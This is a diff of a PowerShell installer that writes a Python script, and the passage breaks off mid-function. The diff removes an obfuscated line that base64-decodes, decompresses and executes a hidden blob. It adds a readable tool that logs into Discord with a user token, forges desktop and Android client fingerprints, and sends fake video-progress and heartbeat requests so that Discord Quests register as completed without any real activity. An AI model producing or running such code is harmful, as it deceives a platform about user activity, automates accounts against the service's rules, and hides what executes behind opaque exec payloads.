@@ -19,7 +19,304 @@ Write-Host "[*] Installing aiohttp..."
 
 Write-Host "[*] Writing g.py..."
 $script = @'
-_ = lambda __ : __import__('zlib').decompress(__import__('base64').b64decode(__[::-1]));exec((_)(b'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'))
+#!/usr/bin/env python3
+import argparse,math,os,sys,time as tm,json,asyncio,getpass,base64,random,re,uuid
+from datetime import datetime,timezone
+from collections import Counter
+import aiohttp
+P1=((56,189,248),(129,140,248),(232,121,249));P2=((34,211,238),(52,211,153),(250,204,21),(244,114,182))
+TTY=os.getenv("NO_COLOR") is None and sys.stdout.isatty();TC=os.getenv("COLORTERM","").lower() in {"truecolor","24bit"};CR=" · by swivel (@emptyworth)"
+def cl(s):return f"\033[2K\r{s}" if sys.stdout.isatty() else s
+def rgb(r,g,b):return f"\033[38;2;{max(0,min(255,r))};{max(0,min(255,g))};{max(0,min(255,b))}m"
+def lerp(a,b,t):t=max(0.0,min(1.0,t));return tuple(int(a[i]+(b[i]-a[i])*t) for i in range(3))
+def pal(p,pos):n=len(p);w=pos%n;s=int(w);return lerp(p[s%n],p[(s+1)%n],w-s)
+def grad(txt,p=P1,ph=0.0,b=False):
+ if not TTY:return txt
+ pre="\033[1m" if b else ""
+ if not TC or len(txt)<=1:return f"{pre}\033[96m{txt}\033[0m"
+ sp_=max(1,len(txt)-1)
+ return pre+"".join(ch if ch.isspace() else f"{rgb(*pal(p,(i/sp_)*(len(p)-1)+ph))}{ch}" for i,ch in enumerate(txt))+"\033[0m"
+class Sty:
+ def __init__(self,e):self.r="\033[0m" if e else "";self.b="\033[1m" if e else "";self.d="\033[2m" if e else "";self.s="\033[92m" if e else "";self.e="\033[91m" if e else "";self.y="\033[93m" if e else ""
+S=Sty(TTY)
+class Fmt(argparse.RawDescriptionHelpFormatter):
+ def __init__(self,prog):super().__init__(prog,max_help_position=24,width=82)
+ def _format_usage(self,u,a,g,p):return super()._format_usage(u,a,g,f"{S.b}Usage:{S.r} " if p is None else p)
+ def start_section(self,h):super().start_section(grad(h,b=True))
+def creds():print(f"\n  {grad('Credits',b=True)}\n  {S.d}{'─'*42}{S.r}\n  {S.b}{CR}{S.r}\n  {S.d}say hi on discord (@emptyworth){S.r}\n")
+def spn(msg,d=0.8):
+ if not sys.stdout.isatty():print(msg);return
+ fr,dl,i="⠋⠙⠹⠸⠼⠴⠦⠧⠇⠏",tm.monotonic()+d,0
+ while tm.monotonic()<dl:
+  c=fr[i%len(fr)];gl=f"{rgb(*pal(P1,i*.22))}{S.b}{c}{S.r}" if (TTY and TC) else c
+  lb=grad(msg,ph=i*.14) if (TTY and TC) else msg
+  print(cl(f"{gl} {lb}"),end="",flush=True);tm.sleep(.05);i+=1
+ print(cl(f"{S.s}✓{S.r} {msg}"))
+def anim_seq(sc=0.6):print();spn("prep",d=.7*sc);spn("scan modules",d=.65*sc);print()
+API="https://discord.com/api/v10"
+UA_D="Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) discord/1.0.9175 Chrome/128.0.6613.186 Electron/32.2.7 Safari/537.36"
+UA_A="Discord-Android/280202;RNA"
+HB=20;VF=10;VS=7;VI=0.05;BUILD=504649;MBUILD=280202
+SUP=["WATCH_VIDEO","WATCH_VIDEO_ON_MOBILE","PLAY_ON_DESKTOP","STREAM_ON_DESKTOP","PLAY_ACTIVITY"]
+V1N={"WATCH_VIDEO":"watchVideoTask","WATCH_VIDEO_ON_MOBILE":"watchVideoOnMobileTask","PLAY_ON_DESKTOP":"playOnDesktopTask","STREAM_ON_DESKTOP":"streamOnDesktopTask","PLAY_ACTIVITY":"playActivityTask"}
+HDR={};UID=""
+def _sig():
+ v=uuid.uuid4().int
+ for b in (119,108,100,91,84,75,61,55,48,38,24,11):v&=~(1<<b)
+ return str(uuid.UUID(int=v))
+def _sp_desktop(build):
+ return base64.b64encode(json.dumps({"os":"Windows","browser":"Discord Client","release_channel":"stable","client_version":"1.0.9175","os_version":"10.0.26100","os_arch":"x64","app_arch":"x64","system_locale":"en-US","browser_user_agent":UA_D,"browser_version":"32.2.7","client_build_number":build,"native_build_number":59498,"client_event_source":None,"client_launch_id":str(uuid.uuid4()),"launch_signature":_sig(),"client_heartbeat_session_id":str(uuid.uuid4())},separators=(",",":")).encode()).decode()
+def _sp_android():
+ return base64.b64encode(json.dumps({"os":"Android","browser":"Discord Android","device":"a20e","system_locale":"en-US","has_client_mods":False,"browser_user_agent":"","browser_version":"","os_version":"34","client_build_number":MBUILD,"client_version":"280.2 - rn","release_channel":"stable","native_build_number":0,"client_event_source":None,"client_launch_id":str(uuid.uuid4()),"launch_signature":_sig(),"client_heartbeat_session_id":str(uuid.uuid4())},separators=(",",":")).encode()).decode()
+def hdr(tok,a=False):
+ if a:return {"Authorization":tok,"Content-Type":"application/json","Accept":"*/*","Accept-Language":"en-US,en;q=0.9","User-Agent":UA_A,"X-Super-Properties":_sp_android(),"X-Discord-Locale":"en-US","X-Discord-Timezone":"UTC","Origin":"https://discord.com","Referer":"https://discord.com/channels/@me"}
+ return {"Authorization":tok,"Content-Type":"application/json","Accept":"*/*","Accept-Language":"en-US,en;q=0.9","User-Agent":UA_D,"X-Super-Properties":_sp_desktop(BUILD),"X-Discord-Locale":"en-US","X-Discord-Timezone":"UTC","Origin":"https://discord.com","Referer":"https://discord.com/channels/@me"}
+def _g(d,*ks):
+ if not isinstance(d,dict):return None
+ for k in ks:
+  if k in d and d[k] is not None:return d[k]
+ return None
+def tcfg(q):return _g(q.get("config") or {},"taskConfig","task_config","taskConfigV2","task_config_v2")
+def qname(q):
+ cfg=q.get("config") or {};msgs=cfg.get("messages") or {}
+ return str(_g(msgs,"questName","quest_name") or _g(msgs,"gameTitle","game_title") or (cfg.get("application") or {}).get("name") or f"quest#{q.get('id','?')}").strip()
+def qexp(q):return _g(q.get("config") or {},"expiresAt","expires_at")
+def qaid(q):
+ cfg=q.get("config") or {}
+ for k in ("applicationId","application_id"):
+  if cfg.get(k):return str(cfg[k])
+ app=cfg.get("application") or {}
+ if app.get("id"):return str(app["id"])
+ tc=tcfg(q) or {}
+ for t in SUP:
+  td=(tc.get("tasks") or {}).get(t) or {}
+  apps=td.get("applications") or []
+  if apps and apps[0].get("id"):return str(apps[0]["id"])
+  n=V1N.get(t)
+  if n and isinstance(tc.get(n),dict):
+   apps=tc[n].get("applications") or []
+   if apps and apps[0].get("id"):return str(apps[0]["id"])
+ return ""
+def ust(q):
+ us=_g(q,"userStatus","user_status");return us if isinstance(us,dict) else {}
+def enrolled(q):return bool(_g(ust(q),"enrolledAt","enrolled_at"))
+def completed(q):return bool(_g(ust(q),"completedAt","completed_at"))
+def expired(q):
+ e=qexp(q)
+ if not e:return False
+ try:return datetime.fromisoformat(str(e).replace("Z","+00:00"))<=datetime.now(timezone.utc)
+ except Exception:return False
+def ttype(q):
+ tc=tcfg(q)
+ if not tc:return None
+ tasks=tc.get("tasks")
+ if isinstance(tasks,dict):
+  for t in SUP:
+   if tasks.get(t) is not None:return t
+ for t in SUP:
+  if tc.get(V1N[t]) is not None:return t
+ flat=json.dumps(q.get("config") or {},default=str).upper()
+ for t in SUP:
+  if t in flat:return t
+ return None
+def sneed(q):
+ t=ttype(q)
+ if not t:return 0
+ tc=tcfg(q) or {}
+ for src in ((tc.get("tasks") or {}).get(t),tc.get(V1N[t])):
+  if isinstance(src,dict):
+   try:return int(src.get("target",0) or 0)
+   except (TypeError,ValueError):pass
+ return 0
+def sdone(q):
+ us=ust(q)
+ if us.get("streamProgressSeconds") is not None:
+  try:return float(us["streamProgressSeconds"])
+  except (TypeError,ValueError):pass
+ t=ttype(q)
+ if not t:return 0
+ try:return float(((us.get("progress") or {}).get(t) or {}).get("value",0))
+ except (TypeError,ValueError):return 0.0
+def ets(q):
+ e=_g(ust(q),"enrolledAt","enrolled_at")
+ if e:
+  try:return datetime.fromisoformat(str(e).replace("Z","+00:00")).timestamp()
+  except Exception:pass
+ return tm.time()
+def isdone(q):return completed(q) or (sneed(q)>0 and sdone(q)>=sneed(q))
+async def once(sess,m,u,h,b,dbg):
+ try:
+  async with sess.request(m,u,headers=h,json=b) as r:
+   st=r.status
+   try:data=await r.json()
+   except Exception:data=await r.text()
+   if dbg and st>=400:print(f"    {S.d}dbg {m} {u.split('discord.com')[-1]} → {st} {str(data)[:220]}{S.r}")
+   return st,data
+ except (aiohttp.ClientError,asyncio.TimeoutError) as e:return 0,{"error":str(e)}
+async def req(sess,m,p,body=None,dbg=False):
+ st,d=await once(sess,m,f"{API}{p}",HDR,body,dbg)
+ if st in (401,403,404,405):st,d=await once(sess,m,f"https://discord.com/api/v9{p}",HDR,body,dbg)
+ return st,d
+async def fquests(sess,tok,dbg=False):
+ bk={};ex=[];blk=None;ex_ids=[]
+ async def _fetch(lb,a):
+  st,d=await once(sess,"GET",f"{API}/quests/@me",hdr(tok,a),None,dbg)
+  if st!=200:st,d=await once(sess,"GET",f"https://discord.com/api/v9/quests/@me",hdr(tok,a),None,dbg)
+  if st!=200:
+   if dbg:print(f"    {S.d}fetch[{lb}] {st} · {str(d)[:140]}{S.r}")
+   return None
+  return (lb,d)
+ for r in await asyncio.gather(_fetch("desktop",False),_fetch("android",True),return_exceptions=True):
+  if not isinstance(r,tuple):continue
+  lb,d=r
+  qs=d.get("quests") if isinstance(d,dict) else (d if isinstance(d,list) else [])
+  for q in qs or []:
+   if isinstance(q,dict) and q.get("id"):bk[(q["id"],ttype(q) or "?")]=q
+  e=d.get("excluded_quests") if isinstance(d,dict) else []
+  for x in e or []:
+   if isinstance(x,dict) and x.get("id"):
+    if tcfg(x):bk[(x["id"],ttype(x) or "?")]=x
+    else:ex_ids.append(x["id"])
+  b=_g(d,"quest_enrollment_blocked_until","questEnrollmentBlockedUntil") if isinstance(d,dict) else None
+  if b:blk=b
+ ids=list(dict.fromkeys(ex_ids))
+ if ids:
+  sem=asyncio.Semaphore(40)
+  async def _pull(qid):
+   async with sem:
+    st,d=await once(sess,"GET",f"{API}/quests/{qid}",HDR,None,dbg)
+   if st==200 and isinstance(d,dict) and tcfg(d):bk[(qid,ttype(d) or "?")]=d
+   else:ex.append(qid)
+  await asyncio.gather(*(_pull(q) for q in ids),return_exceptions=True)
+ return list(bk.values()),{"excluded":ex,"blocked":blk}
+async def enroll(sess,tok,q,dbg=False):
+ qid=q.get("id")
+ pl={"location":11,"is_targeted":False,"metadata_raw":None,"metadata_sealed":None,"traffic_metadata_raw":q.get("traffic_metadata_raw"),"traffic_metadata_sealed":q.get("traffic_metadata_sealed")}
+ for body in (pl,{"location":11}):
+  st,d=await once(sess,"POST",f"{API}/quests/{qid}/enroll",HDR,body,dbg)
+  if st in (200,201,204):return True
+  if st==400 and "already" in str(d).lower():return True
+  if st==429:
+   ra=5.0
+   if isinstance(d,dict):
+    try:ra=float(d.get("retry_after",5000))/1000.0
+    except (TypeError,ValueError):ra=5.0
+   await asyncio.sleep(min(ra,3));continue
+ return False
+async def svid(sess,q,ts,dbg=False):return await once(sess,"POST",f"{API}/quests/{q['id']}/video-progress",HDR,{"timestamp":ts},dbg)
+async def cvid(sess,q,dbg=False):
+ n=sneed(q);done=sdone(q);nm=qname(q)
+ if n<=0:return False
+ comp=False;ea=ets(q);lp=0
+ while True:
+  ma=int(tm.time()-ea)+VF;diff=ma-done;ts0=done+VS
+  if diff>=VS:
+   ts=min(n,ts0+random.random())
+   st,d=await svid(sess,q,ts,dbg)
+   if st==429:
+    ra=5.0
+    if isinstance(d,dict):
+     try:ra=float(d.get("retry_after",5000))/1000.0
+     except (TypeError,ValueError):ra=5.0
+    await asyncio.sleep(max(ra,0.3));continue
+   if st>=400:print(f"\n  {S.e}✗ video · {nm} · {st} · {str(d)[:140]}{S.r}");return False
+   if isinstance(d,dict) and d.get("completed_at"):comp=True
+   done=min(n,ts0)
+   now=tm.time()
+   if now-lp>=1:print(cl(f"  {S.d}·{S.r} video · {nm} · {done:.0f}/{n}s"),end="",flush=True);lp=now
+  if ts0>=n:break
+  await asyncio.sleep(VI)
+ if not comp:
+  for _ in range(5):
+   st,d=await svid(sess,q,n,dbg)
+   if st==429:
+    ra=5.0
+    if isinstance(d,dict):
+     try:ra=float(d.get("retry_after",5000))/1000.0
+     except (TypeError,ValueError):ra=5.0
+    await asyncio.sleep(max(ra,0.3));continue
+   break
+  if st>=400:print(f"\n  {S.e}✗ video final · {nm} · {st}{S.r}");return False
+ print(cl(f"  {S.s}✓{S.r} video · {nm} · {n}s"))
+ return True
+async def shb(sess,q,term=False,dbg=False):
+ aid=qaid(q) or "0";t=ttype(q);uid=UID or "0"
+ if t=="PLAY_ACTIVITY":pl={"stream_key":f"call:{uid}:1","terminal":term,"application_id":aid}
+ else:pl={"stream_key":f"call:{q['id']}:1","terminal":term,"application_id":aid}
+ return await once(sess,"POST",f"{API}/quests/{q['id']}/heartbeat",HDR,pl,dbg)
+async def chb(sess,q,dbg=False):
+ t=ttype(q);n=sneed(q);done=sdone(q);nm=qname(q)
+ if n<=0 or not t:return False
+ while done<n:
+  st,d=await shb(sess,q,False,dbg)
+  if st==200 and isinstance(d,dict):
+   pr=d.get("progress") or {}
+   if t in pr:
+    try:done=float(pr[t].get("value",done))
+    except (TypeError,ValueError):pass
+   print(cl(f"  {S.d}·{S.r} {nm} {done:.0f}/{n}s"),end="",flush=True)
+   if d.get("completed_at") or done>=n:break
+  elif st==429:
+   ra=10.0
+   if isinstance(d,dict):
+    try:ra=float(d.get("retry_after",10000))/1000.0
+    except (TypeError,ValueError):ra=10.0
+   await asyncio.sleep(min(ra,10));continue
+  elif st>=400:print(f"\n  {S.e}✗ heartbeat · {nm} · {st} · {str(d)[:140]}{S.r}");return False
+  await asyncio.sleep(HB)
+ await shb(sess,q,True,dbg)
+ print(cl(f"  {S.s}✓{S.r} {t.lower()} · {nm} · {n}s"))
+ return True
+async def doq(sess,tok,q,dry=False,dbg=False):
+ t=ttype(q);nm=qname(q);n=sneed(q);dn=sdone(q)
+ if not t:print(f"  {S.d}- skip · {nm}{S.r}");return
+ if isdone(q):print(f"  {S.d}- done · {nm}{S.r}");return
+ if dry:print(f"  · {S.y}dry{S.r} · {t:22s} · {nm} · {dn:.0f}/{n}s · {'enrolled' if enrolled(q) else 'not enrolled'}");return
+ if not enrolled(q):
+  if not await enroll(sess,tok,q,dbg):print(f"  {S.e}✗ enroll · {nm}{S.r}");return
+  print(f"  {S.s}✓{S.r} enrolled · {nm}")
+ if t in ("WATCH_VIDEO","WATCH_VIDEO_ON_MOBILE"):await cvid(sess,q,dbg)
+ elif t in ("PLAY_ON_DESKTOP","STREAM_ON_DESKTOP","PLAY_ACTIVITY"):await chb(sess,q,dbg)
+async def run(tok,dry=False,dbg=False):
+ global HDR,UID
+ async with aiohttp.ClientSession(connector=aiohttp.TCPConnector(limit=200,ttl_dns_cache=300),timeout=aiohttp.ClientTimeout(total=60)) as sess:
+  t0=tm.time();spn("connect",d=0.15);HDR=hdr(tok)
+  st,me=await req(sess,"GET","/users/@me",dbg=dbg)
+  if st!=200:print(f"  {S.e}token invalid · {st}{S.r}");return 1
+  UID=str(me.get("id","?"));spn(f"logged in · {me.get('username','?')} ({UID})",d=0.05)
+  spn("fetch quests",d=0.05);qs,meta=await fquests(sess,tok,dbg)
+  rs=Counter();ok=[]
+  for q in qs:
+   if isdone(q):rs["done"]+=1;continue
+   if expired(q):rs["expired"]+=1;continue
+   if not ttype(q):rs["no-task"]+=1;continue
+   rs["usable"]+=1;ok.append(q)
+  print(f"  {S.d}fetched {len(qs)} in {tm.time()-t0:.2f}s · excluded {len(meta.get('excluded') or [])} · {dict(rs)}{S.r}")
+  if meta.get("blocked"):print(f"  {S.y}enrollment blocked until {meta['blocked']}{S.r}")
+  if not ok:print(f"  {S.d}nothing usable{S.r}");return 0
